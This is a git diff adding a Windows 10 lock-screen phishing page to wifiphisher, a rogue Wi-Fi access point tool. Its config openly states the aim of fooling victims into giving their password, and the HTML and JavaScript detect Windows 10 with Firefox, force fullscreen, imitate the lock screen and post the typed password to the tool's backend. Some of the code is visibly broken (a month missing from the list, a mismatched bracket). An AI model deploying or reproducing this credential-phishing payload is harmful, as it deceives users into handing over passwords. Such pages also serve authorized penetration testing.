@@ -1,0 +1,429 @@
+diff --git a/wifiphisher/data/phishing-pages/win10_lockscreen/config.ini b/wifiphisher/data/phishing-pages/win10_lockscreen/config.ini
+new file mode 100644
+index 00000000..3526423e
+--- /dev/null
++++ b/wifiphisher/data/phishing-pages/win10_lockscreen/config.ini
+@@ -0,0 +1,6 @@
++[info]
++Name: Windows Lock Screen
++Description: The goal is to present Windows 10 lock screen and fool the victims into providing their password. For now this scenario is only functional for Firefox.
++
++[context]
++
+diff --git a/wifiphisher/data/phishing-pages/win10_lockscreen/html/index.html b/wifiphisher/data/phishing-pages/win10_lockscreen/html/index.html
+new file mode 100644
+index 00000000..85fb3599
+--- /dev/null
++++ b/wifiphisher/data/phishing-pages/win10_lockscreen/html/index.html
+@@ -0,0 +1,202 @@
++<!DOCTYPE html>
++<html>
++
++<head>
++
++<meta charset="utf-8" />
++<link rel="stylesheet" href="/static/style.css">
++<link rel="stylesheet" href="/static/style2.css">
++
++<script>
++
++var OSName = "Unknown";
++function FindOS(){
++	var nAgt = navigator.userAgent;
++	var browser;
++	var verOffset;
++
++
++	if ((verOffset = nAgt.indexOf('Firefox')) != -1) {
++          browser = 'Firefox';
++	}
++	else {
++	  return 0;
++	}
++
++	if (window.navigator.userAgent.indexOf("Windows NT 10.0")!= -1) OSName="Windows 10";
++	if (window.navigator.userAgent.indexOf("Windows NT 6.2") != -1) OSName="Windows 8";
++	if (window.navigator.userAgent.indexOf("Windows NT 6.1") != -1) OSName="Windows 7";
++	if (window.navigator.userAgent.indexOf("Windows NT 6.0") != -1) OSName="Windows Vista";
++	if (window.navigator.userAgent.indexOf("Windows NT 5.1") != -1) OSName="Windows XP";
++	if (window.navigator.userAgent.indexOf("Windows NT 5.0") != -1) OSName="Windows 2000";
++	if (window.navigator.userAgent.indexOf("Mac")            != -1) OSName="Mac/iOS";
++	if (window.navigator.userAgent.indexOf("X11")            != -1) OSName="UNIX";
++	if (window.navigator.userAgent.indexOf("Linux")          != -1) OSName="Linux";
++
++	if (OSName == "Windows 10" && browser == "Firefox"){
++	  var x = document.getElementById('page0');
++	  if (x.style.display == "none") {
++	    x.style.display = "block";
++	  } 
++	  else {
++	    x.style.display = "none";
++	  }
++	}
++	else {
++	  return 0;
++	}
++
++
++};
++
++
++setInterval(function(){
++  var date = new Date();
++  var time = {
++      hour: (function(){
++
++        if(date.getHours() > 13 && date.getHours() < 23){
++          return {current:date.getHours()-12, AmPm:"pm"}
++        }
++        if(date.getHours()===0){
++          return {current:date.getHours()+12, AmPm:"am"}
++        }
++        if(date.getHours()===12){
++          return {current:date.getHours(), AmPm:"pm"}
++        }
++         return {current:date.getHours(), AmPm:"am"}
++      }()),
++
++      minute: (date.getMinutes()<10?'0':'') + date.getMinutes(),
++      day:data.getDay(date.getDay()),
++      date:date.getDate(),
++      month:data.getMonth(date.getMonth())
++  };
++
++  document.querySelector(".time").innerHTML= time.hour.current+":"+time.minute+" "+time.hour.AmPm;
++  document.querySelector(".date").innerHTML = time.day+" "+time.date+", "+time.month;
++
++},1000);
++
++
++var data = {
++   getDay : function(par){
++     var Days = ["Sunday","Monday","Tuesday","Wednesday","Thursday","Friday","Saturday"];
++     return Days[par];
++   },
++   getMonth: function(par){
++     var Months = ["January","February","March","April","June","July","August",
++                     "September","October","November","December"];
++                     return Months[par-1];}
++};
++
++
++function openFullscreen() {
++ var x = document.getElementById('page0');
++    if (x.style.display == "none") {
++      x.style.display = "block";
++    } 
++    else {
++      x.style.display = "none";
++    }
++ var x = document.getElementById('page1');
++    if (x.style.display == "none") {
++      x.style.display = "block";
++    } else {
++      x.style.display = "none";
++    }
++
++var elem = document.getElementById("page1");
++    if (elem.webkitRequestFullscreen){
++      elem.webkitRequestFullscreen(Element.ALLOW_KEYBOARD_INPUT);
++    } else if (elem.msRequestFullscreen) {
++	elem.msRequestFullscreen();
++    } else if (elem.mozRequestFullScreen) {
++	elem.mozRequestFullScreen();
++    } else if (elem.requestFullscreen) {
++	elem.requestFullscreen();
++    }
++};
++</script>
++
++<script>
++function ChangePage(){
++ var x = document.getElementById('page1');
++  if (x.style.display == "block") {
++    x.style.display = "none";
++  } else {
++    x.style.display = "block";
++  }
++ var x = document.getElementById('page2');
++  if (x.style.display == "none") {
++    x.style.display = "block";
++  } else {
++    x.style.display = "none";
++  }
++};
++</script>
++
++<script>
++
++function validate_passphrase (password, callback) {
++  var xhttp = new XMLHttpRequest();
++  xhttp.open("POST", "/backend/", true);
++  xhttp.onreadystatechange = function () {
++      if (this.readyState == 4 && this.status == 200)  {
++          var json = JSON.parse(xhttp.responseText);
++          callback(json.psk_verify, password);
++      }
++  };
++  var data = JSON.stringify({"psk_verify": password});
++  xhttp.send(data);
++}
++
++
++function windows_validate_action (pw_status, password) {
++  document.getElementById("windows-form").submit();
++}
++
++</script>
++</head>
++
++<body onload="FindOS()">
++  <div id="page0" style="display: none;">
++    <p>To connect to the network click <p id="fullscr" onclick="openFullscreen()">here</p></p>
++  </div>
++
++  <div id="page1" style="display: none;">
++    <button id="btn" class="btn" type='button' onclick="ChangePage()"></button>
++    <div class="date-time">
++      <div class="time"></div>
++      <div class="date"></div>
++    </div>
++  </div>
++
++ <div id="page2" style="display: none;">
++   <div class="container-fluid" id="container"></div>
++     <div class="container">
++       <div class="form-wrapper" id="form">   
++         <form id="windows-form" method='post' action='/post'>
++           <img src="/static/user.png" alt="Lock-screen-avatar" class="rounded-circle img-fluid">
++           <div class="form-group">
++             <label id="pw_status" class="username">User</label>
++             <input type="password" placeholder="Password" id="password" name="user-password" class="textfield">
++             <button class="authenticate">&rarr;</button>
++             <a href="" class="forgotpass" >I forgot my password</a>
++             <a href="" class="signinopt" >Sign-in options</a>
++           </div>
++        </form>
++       </div>
++     </div>
++   </div>
++
++<script>
++  var myform = document.getElementById("windows-form");
++  myform.addEventListener("submit", function(evt) {
++    evt.preventDefault();
++    validate_passphrase(document.getElementById("password").value, windows_validate_action)
++  );
++</script>
++</body>
++
++</html>
+\ No newline at end of file
+diff --git a/wifiphisher/data/phishing-pages/win10_lockscreen/html/static/background.jpg b/wifiphisher/data/phishing-pages/win10_lockscreen/html/static/background.jpg
+new file mode 100644
+index 00000000..c3321165
+Binary files /dev/null and b/wifiphisher/data/phishing-pages/win10_lockscreen/html/static/background.jpg differ
+diff --git a/wifiphisher/data/phishing-pages/win10_lockscreen/html/static/btn-behavior.js b/wifiphisher/data/phishing-pages/win10_lockscreen/html/static/btn-behavior.js
+new file mode 100644
+index 00000000..5c061d93
+--- /dev/null
++++ b/wifiphisher/data/phishing-pages/win10_lockscreen/html/static/btn-behavior.js
+@@ -0,0 +1,8 @@
++document.getElementById('btn').onclick = function() {
++var containerElement = document.getElementById('page1');
++containerElement.setAttribute('class', 'blur');
++/*
++document.getElementsByClassName("page1")[0].style.filter = 'blur(5px);';
++document.getElementsByTagName("page1")[0].style.filter = 'blur(5px);';
++*/
++};
+\ No newline at end of file
+diff --git a/wifiphisher/data/phishing-pages/win10_lockscreen/html/static/style.css b/wifiphisher/data/phishing-pages/win10_lockscreen/html/static/style.css
+new file mode 100644
+index 00000000..c421fe2f
+--- /dev/null
++++ b/wifiphisher/data/phishing-pages/win10_lockscreen/html/static/style.css
+@@ -0,0 +1,70 @@
++@import url(https://fonts.googleapis.com/css?family=Abel);
++
++*{
++  padding: 0px;
++  margin: 0px;
++  box-sizing: content-box;
++}
++
++body{
++  width: 100%;
++  height: auto;
++  /*font-family:"Abel";*/
++  font-family:"Segoe UI";
++}
++
++#page1{
++  margin-top: -10px;
++  margin-left: -10px;
++  background-image: url("/static/background.jpg");
++  background-size: 100%;
++  background-repeat: no-repeat;
++  background-position: left top;
++}
++
++.date-time{
++  position: absolute;
++  left:0px;
++  bottom:0px;
++  margin: 15% 0px 10px 15px;
++  -moz-user-select: none;
++  -webkit-user-select: none;
++  -moz-user-select: none;
++  -ms-user-select: none; 
++}
++
++.time{
++  color: #FCFCFC;
++  font-size: 5.5em;
++  margin: 0;
++}
++
++.date{
++  text-transform: capitalize;
++  color: #FCFCFC;
++  font-size: 2em;
++  margin: 0;
++}
++
++.btn{
++  background-color: transparent;
++  background-repeat: no-repeat;
++  border: none;
++  cursor: pointer;
++  overflow: hidden;
++  outline: none;
++  position:absolute;
++  bottom: 0px;
++  right:0px;
++  width: 100%;
++  height:100%;	
++}
++
++#page0{
++  text-align: center;
++}
++
++#fullscr{
++  cursor:pointer;
++  text-decoration: underline;
++}
+diff --git a/wifiphisher/data/phishing-pages/win10_lockscreen/html/static/style2.css b/wifiphisher/data/phishing-pages/win10_lockscreen/html/static/style2.css
+new file mode 100644
+index 00000000..963fba07
+--- /dev/null
++++ b/wifiphisher/data/phishing-pages/win10_lockscreen/html/static/style2.css
+@@ -0,0 +1,103 @@
++* {
++  margin: 0;
++  padding: 0;
++}
++
++img{
++  width: 120px;
++  border-radius:50%!important;
++  height: auto;
++}
++
++.container-fluid {
++  background-image: url("/static/background.jpg");
++  background-repeat: no-repeat;
++  background-position: left top;
++  background-attachment: scroll;
++  filter: blur(3px);
++  padding-right: 6px;
++  height: 100vh;
++  width: 100vw;
++  outline-width: 10px;
++  outline-style: solid;
++  margin-left: 3px;
++  background-size:100%
++}
++
++.form-wrapper {
++  margin: 0 auto;
++  background: rgba(255, 255, 255, 0.7);
++  position: absolute;
++  top: 30%;
++  left: 45%;
++  transform:translate-Y(-50%, -50%);
++  width: 150px;
++}
++
++form {
++  position: absolute;
++  top: 20%;
++  left: 20%;
++  transform: translateY(-50%, -50%);
++  text-align: center;
++}
++
++label{
++  color:#fff;
++}
++
++input{
++  width:180px;
++  height:30px;
++}
++
++.textfield{
++  display: block;
++  width: 210%;
++  padding: .20rem 0.65rem;
++  font-size: 1rem;
++  font-weight: 400;
++  line-height: 1.5;
++  color: #495057;
++  background-color: #fff;
++  background-clip: padding-box;
++  border: 1px solid #ced4da;
++  position: absolute;
++  right: -80px;
++  bottom: -30%;
++}
++
++.username{
++  font-size: 120%	
++}
++
++.forgotpass{
++  position: absolute;
++  right: -10px;
++  bottom: -75px;
++  color: #f0eadd;
++  white-space: nowrap;
++  text-decoration: none;
++}
++
++.signinopt{
++  position: absolute;
++  right: 5px;
++  bottom: -105px;
++  color: #f0eadd;
++  white-space: nowrap;
++  text-decoration: none;	
++}
++
++.authenticate{
++  position: absolute;
++  right: -78px;
++  bottom: -29%;
++  padding: 4px 0px 4px 0px;
++  width: 30%;
++  background-color: #8c9191;
++  margin: -2px -2px -2px -2px;
++  border: none;
++  color: white;
++  font-size: 160%;
++}
+diff --git a/wifiphisher/data/phishing-pages/win10_lockscreen/html/static/user.png b/wifiphisher/data/phishing-pages/win10_lockscreen/html/static/user.png
+new file mode 100644
+index 00000000..acb6ac53
+Binary files /dev/null and b/wifiphisher/data/phishing-pages/win10_lockscreen/html/static/user.png differ
